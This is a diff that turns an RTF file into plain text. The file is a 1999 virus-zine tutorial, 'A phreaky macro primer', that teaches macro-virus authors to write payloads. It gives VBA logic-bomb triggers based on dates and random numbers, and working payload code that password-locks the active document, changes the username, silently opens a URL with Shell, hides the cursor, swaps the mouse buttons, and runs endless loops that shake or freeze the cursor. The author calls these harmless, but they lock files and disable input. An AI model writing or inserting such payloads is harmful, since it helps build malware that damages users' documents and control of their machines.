@@ -1,321 +1,303 @@
-{\rtf1\ansi\deff0{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
-{\colortbl ;\red192\green192\blue192;}
-\viewkind4\uc1\pard\cf1\lang3079\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
-                                                      ?    ?    ?        \par
-                                                        ?  ____  \par
-                                                          /    \\ ?\par
-      \b A phreaky macro primer v0.1                     \b0 ?  / \\ _  \\  ?\par
-      .by jackie / Metaphase                            ( .\b o o\b0 .  ) ___\par
-                                                      __/   ^    \\/   \\\par
-                                                     /  \\___o____      \\\par
-=-=[\b  Payloads \b0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-\par
-\par
-     .What is a payload?\par
-     .Triggers\par
-     .Basic payloads\par
-     .Phunny payloads\tab\par
-   \par
-   [ \b Music\b0  ]\par
-\par
-     .Incubus .S.C.i.E.N.C.E.\par
-     .Ryker's .Brother against brother\par
-     .Keith Caputo .Died Laughing\par
-\par
-\par
-\b .What is a payload?\par
-\b0\par
-   The payload is one of the reasons viruses are made, to deliver a certain\par
-effect or  message to the " world outside ", a kind of electronic graffiti.\par
-This same payload is the one thing that will get the virus noticed,  hunted\par
-and killed  though.  Payloads are generally  triggered by  logic bombs  and\par
-often produce graphical,  musical or destructive effects.  A lot of viruses\par
-with destructive  side effects are  not even intentionally  destructive but\par
-are the result of poor programming skills. The most successful virus from a\par
-infecting point of view is the virus without a payload, it will not attract\par
-attention to itself through any side effect.              [Taken from VDAT]\par
-\par
-\par
-\b .Triggers\par
-\b0\par
-   What the hell are triggers?  Well,  the trigger activates  your payload.\par
-This trigger can be nearly everything, a date, a time, a day, a random num-\par
-ber,  etc.  I will show you here a few common  trigger methods that you can\par
-use in your creation. First of all the basic one, checking the date.\par
-\par
- If Day(Now()) = 31 Then\par
-  '<- Your payload here ;)\par
- End If\par
-\par
-   As you may see,  this one checks if the day  is the 31st of a  month and\par
-activates the payload. You can combine it with for  example with a specific\par
-month or time.\par
-\par
- If Day(Now()) = 31 And Month(Now()) < 5 Then\par
-  '<- Your payload here ;)\par
- End If\par
-\par
-   This one would  activate our payload  only on every 31st of  the current\par
-month after may. Here an example to combine it with time.\par
-\par
- If Day(Now()) = 31 And Hour(Now()) < 10 Then\par
-  '<- Your payload here ;)\par
- End If\par
-\par
-   This one would  activate it on every 31st after  ten o'clock.  Ok, now a\par
-list of some commands you can use for your trigger.\par
-\par
- Day(Now()) - Checks for the current day\par
- Month(Now()) - Checks for the current month\par
- Year(Now()) - Checks for the current year\par
- Hour(Now()) - Checks for the current hour\par
- Minute(Now()) - Checks for the current minute\par
- Second(Now()) - Checks for the current second\par
- WeekDay(Now()) - Checks for the current weekday\par
-\par
- ...etc. A good idea is it to combine those different triggers. Another one\par
-I will explain  you is a random trigger.  You can use a random trigger in a\par
-lot of different methods. For example use it with a random number.\par
-\par
- If Int(Rnd * 5) = 3 Then\par
-  '<- Your payload here ;)\par
- End If\par
-\par
-   As you see, if a number between 0  and 5 is 3 then activate our payload.\par
-Or you do something like this to activate it on a random day.\par
-\par
- If Day(Now()) = Int(Rnd * 31) + 1 Then\par
-  '<- Your payload here ;)\par
- End If\par
-\par
-   This payload will  activate only if a random  number is equal to the cur\par
-rent day. You can combine this together with day, month whatever...\par
-\par
-   Well, as you see,  there are a lot of  things you can trigger,  just let\par
-your imagination free space.  A few ideas on your way now,  Version-Number,\par
-Username, Caps Lock, etc etc.\par
-\par
-\par
-\b .Basic Payloads\par
-\b0\par
-\i  .Show message\par
-\i0\par
-    To show the user a message, it doesn't need much. I wonder why I putted\par
-this here...\par
-\par
- MsgBox "I am your message!"\par
-\par
-\par
-\i  .Insert password\par
-\i0\par
-    To insert a password for the active document or workbook or whatever.\par
-\par
- ActiveDocument.Password = "Blah!"\par
-\par
-\par
-\i  .Change the caption of the app\par
-\i0\par
-    To change the nice caption of your fav application.\par
-\par
- Application.Caption = "Older than the trees!"\par
-\par
-\par
-\i  .Change Username\par
-\i0\par
-    To change the username ie if the Username in Word is 'Paul'  we can try\par
-to change it using this.\par
-\par
- Application.Username = "jackie"\par
-\par
-\par
-\i .Run hyperlink\par
-\i0\par
-    To run ie a good page.\par
-\par
- Shell "start http://www.coderz.net/jackie/", vbHide\par
-\par
-\par
-    As you see, some nice examples for basic payloads. Now we gonna take a\par
-look on advanced payloads, better ones.\par
-\par
-\par
-\b .Phunny payloads\par
-\b0\par
-    I wrote that payloads once in a tutorial because I was sick of all that\par
-lame macro viruses using lame payloads.  That ones will make stuff with our\par
-cursor. And, you need a basic understanding of using API's in VBA.\par
-\par
-\par
-\i  .Hide the cursor \par
-\i0\par
-    This is an  easy and short  piece of code.  I used it in  my very first\par
-macro virus.  To use this also in your macro you  need to add the following\par
-line in the head part of the virus to declare the needed API call:\par
-\par
- Private Declare Function ShowCursor Lib "USER32" _\par
-  (ByVal fShow As Integer) As Integer\par
-\par
-    This is the api  call for this function. So to show or  hide the cursor\par
-you could use this piece of code:\par
-\par
-    To hide the cursor use:\par
-\par
- While ShowCursor(False) >= 0\par
- Wend\par
-\par
-    To show it again use:\par
-\par
- While ShowCursor(True) < 0\par
- Wend\par
-\par
-    This payload  can be a lot of fun!  What would  you say if  your cursor\par
-gets invisible?  Attention, the cursor is only  invisible for Word or Excel\par
-or whatever  application you may use it,  in Windows the cursor is visible!\par
-\par
-\par
-\i  .Swap the mousebuttons \par
-\i0\par
-    This one is big fun, really. If the user wants to click a menu suddenly\par
-the popupmenu appears! :) You exchange the right button with the left. Also\par
-for this payload you need an API call. Insert following into your code:\par
-\par
- Private Declare Function SwapMouseButton Lib "user32" _\par
-  (ByVal bSwap As Long) As Long\par
-\par
-To swap the buttons and also swap them back you need the following code\par
-\par
-    Swap:\par
-\par
- SwapMouseButton &H2\par
-\par
-    Undo this:\par
-\par
- SwapMouseButton H2\par
-\par
-    Easy isn't it?  Such less code and so annoing to the user! ;) The next\par
-we will talk about is my favourite vba payload ever. Take a look...\par
-\par
-\par
-\i  .Make the cursor go round and round \par
-\i0\par
-    For this payload is a little bit more  code needed then for the others,\par
-but you get  the complete code  here and  actually it is the  best of those\par
-payloads here. If you want to see this payload in action,  look at my cross\par
-infector. It has this payload ... First you need three API calls.\par
-\par
- Private Declare Function SetCursorPos Lib "USER32" _\par
-  (ByVal x As Long, ByVal y As Long) As Long\par
-\par
- Private Declare Function GetCursorPos Lib "USER32" _\par
-  (lpPoint As Punkt) As Long\par
-\par
- Private Declare Sub Sleep Lib "kernel32" _\par
-  (ByVal dwMilliseconds As Long)\par
-\par
-    Then we have to declare a new Type.  I call it 'Punkt' here but you can\par
-use any other name too.\par
-\par
- Private Type Punkt\par
-  xAchse As Long\par
-  yAchse As Long\par
- End Type\par
-\par
-    After that we  take a look at the procedure which starts  this payload.\par
-It's very important to declare the variables as Long. If you don't the pay-\par
-load won't work correct.\par
-\par
- Dim newx As Long\par
- Dim newy As Long\par
- Dim posPunkt As Punkt\par
-\par
-    This here is important...declare as long\par
-    \par
- Do\par
- GetCursorPos posPunkt\par
-\par
-    Get the current position and save it in posPunkt\par
-\par
- newx = Rnd(2)\par
- If newx = 0 Then newx = -5 Else newx = 5\par
-\par
-    Make new random cursor position x...\par
-\par
- newy = Rnd(2)\par
- If newy = 0 Then newy = -5 Else newy = 5\par
-\par
-    Make new random cursor position y...\par
-\par
- SetCursorPos posPunkt.xAchse + newx, posPunkt.yAchse + newy\par
-\par
-    Set the new position...\par
-\par
- Sleep 2\par
-\par
-    Wait for two milliseconds...\par
-\par
- DoEvents\par
- Loop\par
-\par
-    Next move of the cursor...\par
-\par
-    This here is more code but with an amazing effect. The cursor will move\par
-like an earthquake hits the screen. The cursor ' trembles ',  you will see.\par
-The next one  is also a really  good payload.  I got  the idea  right while\par
-writing this tutorial for our zine. So this one is really brand new...\par
-\par
-\par
-\i  .Nail the cursor \par
-\i0\par
-    The cursor won't move.  It remains on the same position. ;) We need the\par
-same API calls as for the last one. Here they are:\par
-\par
- Private Declare Function SetCursorPos Lib "USER32" _\par
-  (ByVal x As Long, ByVal y As Long) As Long\par
-\par
- Private Declare Function GetCursorPos Lib "USER32" _\par
-  (lpPoint As Punkt) As Long\par
-\par
-    Then we have to declare a new Type. It is called 'Punkt' here, remember\par
-you can call it whatever you like...\par
-\par
- Private Type Punkt\par
-  xAchse As Long\par
-  yAchse As Long\par
- End Type\par
-\par
-    Sorry we don't  need the sleep command  again coz our cursor  is nailed\par
-and remains nailed!  So now look at the procedure which starts the paylaod.\par
-\par
-\par
- Dim posPunkt As Punkt\par
-    \par
- GetCursorPos posPunkt\par
-\par
-    Save again the position...\par
-\par
- Do\par
-\par
-    Make a loop again...\par
-\par
- SetCursorPos posPunkt.xAchse, posPunkt.yAchse\par
-\par
-    Set the position.  Everytime at the same position so  the cursor stands\par
-still.\par
-\par
- Loop\par
-\par
-    Play it again Sam! Wow...the cursor won't move anymore!\par
-\par
-\par
-    I hope this here will  inspire you that you  won't write payloads  that\par
-screw up others data and so.  This is what makes macro a bad name and we if\par
-you want to make it a 'good' name use stuff like  this or find your own non\par
-destructive payloads. I think it's a great effect if you nail a cursor than\par
-deleting some files (this can be done by a batch file!).  So in this sense,\par
-happy payload writing!\par
-\par
-                               -End Of Part#11-\par
-\par
-=-=[\b EOF\b0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
-\par
-}
+=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+                                                      ?    ?    ?        
+                                                        ?  ____  
+                                                          /    \ ?
+      A phreaky macro primer v0.1                     ?  / \ _  \  ?
+      .by jackie / Metaphase                            ( .o o.  ) ___
+                                                      __/   ^    \/   \
+                                                     /  \___o____      \
+=-=[ Payloads ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-
+
+     .What is a payload?
+     .Triggers
+     .Basic payloads
+     .Phunny payloads	
+   
+   [ Music ]
+
+     .Incubus .S.C.i.E.N.C.E.
+     .Ryker's .Brother against brother
+     .Keith Caputo .Died Laughing
+
+.What is a payload?
+
+   The payload is one of the reasons viruses are made, to deliver a certain
+effect or  message to the " world outside ", a kind of electronic graffiti.
+This same payload is the one thing that will get the virus noticed,  hunted
+and killed  though.  Payloads are generally  triggered by  logic bombs  and
+often produce graphical,  musical or destructive effects.  A lot of viruses
+with destructive  side effects are  not even intentionally  destructive but
+are the result of poor programming skills. The most successful virus from a
+infecting point of view is the virus without a payload, it will not attract
+attention to itself through any side effect.              [Taken from VDAT]
+
+.Triggers
+
+   What the hell are triggers?  Well,  the trigger activates  your payload.
+This trigger can be nearly everything, a date, a time, a day, a random num-
+ber,  etc.  I will show you here a few common  trigger methods that you can
+use in your creation. First of all the basic one, checking the date.
+
+ If Day(Now()) = 31 Then
+  '<- Your payload here ;)
+ End If
+
+   As you may see,  this one checks if the day  is the 31st of a  month and
+activates the payload. You can combine it with for  example with a specific
+month or time.
+
+ If Day(Now()) = 31 And Month(Now()) < 5 Then
+  '<- Your payload here ;)
+ End If
+
+   This one would  activate our payload  only on every 31st of  the current
+month after may. Here an example to combine it with time.
+
+ If Day(Now()) = 31 And Hour(Now()) < 10 Then
+  '<- Your payload here ;)
+ End If
+
+   This one would  activate it on every 31st after  ten o'clock.  Ok, now a
+list of some commands you can use for your trigger.
+
+ Day(Now()) - Checks for the current day
+ Month(Now()) - Checks for the current month
+ Year(Now()) - Checks for the current year
+ Hour(Now()) - Checks for the current hour
+ Minute(Now()) - Checks for the current minute
+ Second(Now()) - Checks for the current second
+ WeekDay(Now()) - Checks for the current weekday
+
+ ...etc. A good idea is it to combine those different triggers. Another one
+I will explain  you is a random trigger.  You can use a random trigger in a
+lot of different methods. For example use it with a random number.
+
+ If Int(Rnd * 5) = 3 Then
+  '<- Your payload here ;)
+ End If
+
+   As you see, if a number between 0  and 5 is 3 then activate our payload.
+Or you do something like this to activate it on a random day.
+
+ If Day(Now()) = Int(Rnd * 31) + 1 Then
+  '<- Your payload here ;)
+ End If
+
+   This payload will  activate only if a random  number is equal to the cur
+rent day. You can combine this together with day, month whatever...
+
+   Well, as you see,  there are a lot of  things you can trigger,  just let
+your imagination free space.  A few ideas on your way now,  Version-Number,
+Username, Caps Lock, etc etc.
+
+.Basic Payloads
+
+ .Show message
+
+    To show the user a message, it doesn't need much. I wonder why I putted
+this here...
+
+ MsgBox "I am your message!"
+
+ .Insert password
+
+    To insert a password for the active document or workbook or whatever.
+
+ ActiveDocument.Password = "Blah!"
+
+ .Change the caption of the app
+
+    To change the nice caption of your fav application.
+
+ Application.Caption = "Older than the trees!"
+
+ .Change Username
+
+    To change the username ie if the Username in Word is 'Paul'  we can try
+to change it using this.
+
+ Application.Username = "jackie"
+
+.Run hyperlink
+
+    To run ie a good page.
+
+ Shell "start http://www.coderz.net/jackie/", vbHide
+
+    As you see, some nice examples for basic payloads. Now we gonna take a
+look on advanced payloads, better ones.
+
+.Phunny payloads
+
+    I wrote that payloads once in a tutorial because I was sick of all that
+lame macro viruses using lame payloads.  That ones will make stuff with our
+cursor. And, you need a basic understanding of using API's in VBA.
+
+ .Hide the cursor 
+
+    This is an  easy and short  piece of code.  I used it in  my very first
+macro virus.  To use this also in your macro you  need to add the following
+line in the head part of the virus to declare the needed API call:
+
+ Private Declare Function ShowCursor Lib "USER32" _
+  (ByVal fShow As Integer) As Integer
+
+    This is the api  call for this function. So to show or  hide the cursor
+you could use this piece of code:
+
+    To hide the cursor use:
+
+ While ShowCursor(False) >= 0
+ Wend
+
+    To show it again use:
+
+ While ShowCursor(True) < 0
+ Wend
+
+    This payload  can be a lot of fun!  What would  you say if  your cursor
+gets invisible?  Attention, the cursor is only  invisible for Word or Excel
+or whatever  application you may use it,  in Windows the cursor is visible!
+
+ .Swap the mousebuttons 
+
+    This one is big fun, really. If the user wants to click a menu suddenly
+the popupmenu appears! :) You exchange the right button with the left. Also
+for this payload you need an API call. Insert following into your code:
+
+ Private Declare Function SwapMouseButton Lib "user32" _
+  (ByVal bSwap As Long) As Long
+
+To swap the buttons and also swap them back you need the following code
+
+    Swap:
+
+ SwapMouseButton &H2
+
+    Undo this:
+
+ SwapMouseButton H2
+
+    Easy isn't it?  Such less code and so annoing to the user! ;) The next
+we will talk about is my favourite vba payload ever. Take a look...
+
+ .Make the cursor go round and round 
+
+    For this payload is a little bit more  code needed then for the others,
+but you get  the complete code  here and  actually it is the  best of those
+payloads here. If you want to see this payload in action,  look at my cross
+infector. It has this payload ... First you need three API calls.
+
+ Private Declare Function SetCursorPos Lib "USER32" _
+  (ByVal x As Long, ByVal y As Long) As Long
+
+ Private Declare Function GetCursorPos Lib "USER32" _
+  (lpPoint As Punkt) As Long
+
+ Private Declare Sub Sleep Lib "kernel32" _
+  (ByVal dwMilliseconds As Long)
+
+    Then we have to declare a new Type.  I call it 'Punkt' here but you can
+use any other name too.
+
+ Private Type Punkt
+  xAchse As Long
+  yAchse As Long
+ End Type
+
+    After that we  take a look at the procedure which starts  this payload.
+It's very important to declare the variables as Long. If you don't the pay-
+load won't work correct.
+
+ Dim newx As Long
+ Dim newy As Long
+ Dim posPunkt As Punkt
+
+    This here is important...declare as long
+    
+ Do
+ GetCursorPos posPunkt
+
+    Get the current position and save it in posPunkt
+
+ newx = Rnd(2)
+ If newx = 0 Then newx = -5 Else newx = 5
+
+    Make new random cursor position x...
+
+ newy = Rnd(2)
+ If newy = 0 Then newy = -5 Else newy = 5
+
+    Make new random cursor position y...
+
+ SetCursorPos posPunkt.xAchse + newx, posPunkt.yAchse + newy
+
+    Set the new position...
+
+ Sleep 2
+
+    Wait for two milliseconds...
+
+ DoEvents
+ Loop
+
+    Next move of the cursor...
+
+    This here is more code but with an amazing effect. The cursor will move
+like an earthquake hits the screen. The cursor ' trembles ',  you will see.
+The next one  is also a really  good payload.  I got  the idea  right while
+writing this tutorial for our zine. So this one is really brand new...
+
+ .Nail the cursor 
+
+    The cursor won't move.  It remains on the same position. ;) We need the
+same API calls as for the last one. Here they are:
+
+ Private Declare Function SetCursorPos Lib "USER32" _
+  (ByVal x As Long, ByVal y As Long) As Long
+
+ Private Declare Function GetCursorPos Lib "USER32" _
+  (lpPoint As Punkt) As Long
+
+    Then we have to declare a new Type. It is called 'Punkt' here, remember
+you can call it whatever you like...
+
+ Private Type Punkt
+  xAchse As Long
+  yAchse As Long
+ End Type
+
+    Sorry we don't  need the sleep command  again coz our cursor  is nailed
+and remains nailed!  So now look at the procedure which starts the paylaod.
+
+ Dim posPunkt As Punkt
+    
+ GetCursorPos posPunkt
+
+    Save again the position...
+
+ Do
+
+    Make a loop again...
+
+ SetCursorPos posPunkt.xAchse, posPunkt.yAchse
+
+    Set the position.  Everytime at the same position so  the cursor stands
+still.
+
+ Loop
+
+    Play it again Sam! Wow...the cursor won't move anymore!
+
+    I hope this here will  inspire you that you  won't write payloads  that
+screw up others data and so.  This is what makes macro a bad name and we if
+you want to make it a 'good' name use stuff like  this or find your own non
+destructive payloads. I think it's a great effect if you nail a cursor than
+deleting some files (this can be done by a batch file!).  So in this sense,
+happy payload writing!
+
+                               -End Of Part#11-
+
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+
  
